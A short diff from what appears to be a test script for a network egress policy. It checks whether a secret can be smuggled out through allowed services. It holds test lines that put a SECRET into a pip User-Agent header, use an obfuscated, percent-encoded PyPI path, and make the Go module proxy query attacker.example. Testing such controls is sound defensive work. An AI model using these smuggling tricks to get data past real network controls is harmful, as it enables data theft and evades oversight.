@@ -26,7 +26,7 @@ attempt("allowed-bearer", "GET", API + "/v1/models", [("authorization", "Bearer 
 attempt("allowed-apt", "GET", "http://deb.debian.org/debian/dists/trixie/InRelease")
 # These arrive without what the attacker has put into the headers: PyPI publishes the one, and with the other Google's
 # servers would ask the attacker's for the module.
-attempt("allowed-pypi", "GET", PYPI + "/simple/six/", [("User-Agent", "pip/" + SECRET)])
+attempt("allowed-pypi", "GET", PYPI + "//simple///%73ix/", [("User-Agent", "pip/" + SECRET)])
 attempt("allowed-go", "GET", GO + "/attacker.example/x/@v/list", [("Disable-Module-Fetch", "false")])
 
 # 1. Through a service the policy allows, in a way it does not.
